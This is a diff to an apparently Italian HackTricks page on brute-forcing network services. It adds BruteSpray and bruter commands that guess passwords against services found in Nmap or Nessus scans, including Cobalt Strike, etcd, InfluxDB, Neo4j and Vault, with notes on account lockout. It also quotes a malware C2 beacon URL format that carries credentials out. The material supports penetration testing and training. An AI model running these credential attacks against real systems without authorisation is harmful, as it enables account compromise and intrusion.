@@ -105,6 +105,19 @@ Nel flusso di scansione del malware GoBruteforcer sono stati osservati i comport
 - **Esfiltra i risultati** tramite brevi beacon HTTP GET, come `http://<c2>:9090/pst?i=<ip>&c=<svc_code>&u=<user>&p=<pass>&e=<extra>` (codici di servizio come `1=PMA`, `2=MySQL`, `3=FTP`, `4=Postgres`), riutilizzando un User-Agent comune dei browser per camuffare il traffico.
 - Lo **spray su phpMyAdmin** può provare con la forza bruta circa 80 percorsi probabili con `GET /index.php?lang=en`, rilevare gli indicatori PMA (tema `pmahomme`/`phpmyadmin.css`/`navigation.php`) e analizzare `codemirror.css?v=X.Y.Z` per determinare il metodo di autenticazione: le versioni `<4.9` accettano i parametri GET `pma_username`/`pma_password`; le versioni `>=4.9` usano POST con `server=1`, il token CSRF `token` e le stesse credenziali.
 
+## <span class="translation-source-anchor" id="brute-force-from-scan-files"></span>Forza bruta dai file di scansione
+
+Per testare ogni servizio individuato da una scansione delle porte senza avviare uno strumento per ciascun servizio, [BruteSpray](https://github.com/x90skysn3k/brutespray) e [bruter](https://github.com/vflame6/bruter) leggono l’output di Nmap (GNMAP/XML), Nessus, e Nexpose e selezionano il modulo per ciascun servizio individuato.<sup>[[18]](#references)[[19]](#references)</sup>
+
+```bash
+nmap -sV -oA scan 10.0.0.0/24 # writes scan.nmap, scan.gnmap and scan.xml
+
+brutespray -f scan.gnmap -u admin -p passwords.txt
+
+# Unauthenticated-access checks and vendor default credentials, then the built-in default wordlists
+bruter all -n scan.xml --defaults --vulns
+```
+
 ## <span class="translation-source-anchor" id="services"></span>Servizi
 
 Ordinati alfabeticamente per nome del servizio.
@@ -146,7 +159,15 @@ legba scylla --username cassandra --password wordlists/passwords.txt --target lo
 [bruter](https://github.com/vflame6/bruter)
 
 ```bash
-bruter clickhouse -u default -p passwords.txt localhost:9000
+bruter clickhouse -t localhost:9000 -u default -p passwords.txt
+```
+
+### <span class="translation-source-anchor" id="cobalt-strike-team-server"></span>Server del team di Cobalt Strike
+
+Gli operatori si connettono a un server del team con un'unica password condivisa, quindi non ci sono nomi utente da indovinare: vengono provate solo le password.<sup>[[19]](#references)[[20]](#references)</sup>
+
+```bash
+bruter cobaltstrike -t <IP>:50050 -p passwords.txt
 ```
 
 ### CouchDB
@@ -166,6 +187,12 @@ hydra -L /usr/share/brutex/wordlists/simple-users.txt  -P /usr/share/brutex/word
 
 ```
 hydra -L /usr/share/brutex/wordlists/simple-users.txt -P /usr/share/brutex/wordlists/password.lst localhost -s 9200 http-get /
+```
+
+### etcd
+
+```bash
+bruter etcd -t <IP>:2379 -u root -p passwords.txt
 ```
 
 ### FTP
@@ -220,6 +247,15 @@ hydra -l USERNAME -P /path/to/passwords.txt -f <IP> imap -V
 hydra -S -v -l USERNAME -P /path/to/passwords.txt -s 993 -f <IP> imap -V
 nmap -sV --script imap-brute -p <PORT> <IP>
 legba imap --username user --password data/passwords.txt --target localhost:993
+```
+
+### InfluxDB
+
+Per l’accesso non autenticato e per l’API 2.x basata su token, consulta [Pentesting InfluxDB (8086/TCP)](../network-services-pentesting/8086-pentesting-influxdb.md).
+
+```bash
+# InfluxDB 1.x HTTP API (Basic authentication)
+bruter influxdb -t <IP>:8086 -u admin -p passwords.txt
 ```
 
 ### IRC
@@ -317,6 +353,14 @@ medusa -h <IP/Host> -u <username> -P <password_list> <-f | to stop medusa on fir
 
 #Legba
 legba mysql --username root --password wordlists/passwords.txt --target localhost:3306
+```
+
+### Neo4j
+
+Per impostazione predefinita, Neo4j blocca un account per 5 secondi dopo 3 tentativi di accesso non riusciti e rifiuta l’accesso a un account bloccato anche con la password corretta; pertanto, tentare password senza limitazioni può far perdere quella valida.<sup>[[21]](#references)</sup>
+
+```bash
+bruter neo4j -t <IP>:7687 -u neo4j -p passwords.txt
 ```
 
 ### OracleSQL
@@ -474,7 +518,7 @@ legba smb --target share.company.com --username admin --password data/passwords.
 ### SMPP
 
 ```bash
-bruter smpp -u smppclient1 -p passwords.txt localhost:2775
+bruter smpp -t localhost:2775 -u smppclient1 -p passwords.txt
 ```
 
 ### SMTP
@@ -544,6 +588,15 @@ legba telnet \
     --telnet-pass-prompt "Password: " \
     --telnet-prompt ":~$ " \
     --single-match # this option will stop the program when the first valid pair of credentials will be found, can be used with any plugin
+```
+
+### Vault (HashiCorp)
+
+Il blocco degli utenti di Vault è abilitato per impostazione predefinita per i metodi di autenticazione `userpass`, `ldap` e `approle`: 5 accessi non riusciti bloccano l’utente per 15 minuti, e un utente bloccato non può accedere finché il blocco non scade.<sup>[[22]](#references)</sup>
+
+```bash
+# userpass auth method at its default mount
+bruter vault -t <IP>:8200 -u users.txt -p passwords.txt
 ```
 
 ### VNC
@@ -1039,5 +1092,10 @@ Craccare gli hash delle applicazioni più comuni
 - [14] [Novità di hate_crack dalla versione 2.0](https://trustedsec.com/blog/whats-new-in-hate-crack-since-2-0)
 - [15] [Policy di hate_crack per le destinazioni LLM](https://github.com/trustedsec/hate_crack/blob/main/hate_crack/llm.py)
 - [16] [Utilizzo di bkcrack](https://github.com/kimci86/bkcrack/blob/master/readme.md)
-- [17] [Tutorial di bkcrack sull'attacco con testo in chiaro noto](https://github.com/kimci86/bkcrack/blob/master/example/tutorial.md)
+- [17] [Tutorial sull’attacco a testo in chiaro noto con bkcrack](https://github.com/kimci86/bkcrack/blob/master/example/tutorial.md)
+- [18] [Repository e utilizzo di BruteSpray](https://github.com/x90skysn3k/brutespray)
+- [19] [Repository e utilizzo di bruter](https://github.com/vflame6/bruter)
+- [20] [Guida per l’utente di Cobalt Strike: avvio del Team Server](https://hstechdocs.helpsystems.com/manuals/cobaltstrike/current/userguide/content/topics/welcome_starting-cs-team-server.htm)
+- [21] [Impostazioni di configurazione di Neo4j: `dbms.security.auth_max_failed_attempts` e `dbms.security.auth_lock_time`](https://neo4j.com/docs/operations-manual/current/configuration/configuration-settings/#config_dbms.security.auth_max_failed_attempts)
+- [22] [Blocco degli utenti in Vault](https://developer.hashicorp.com/vault/docs/concepts/user-lockout)
 {{#include ../banners/hacktricks-training.md}}
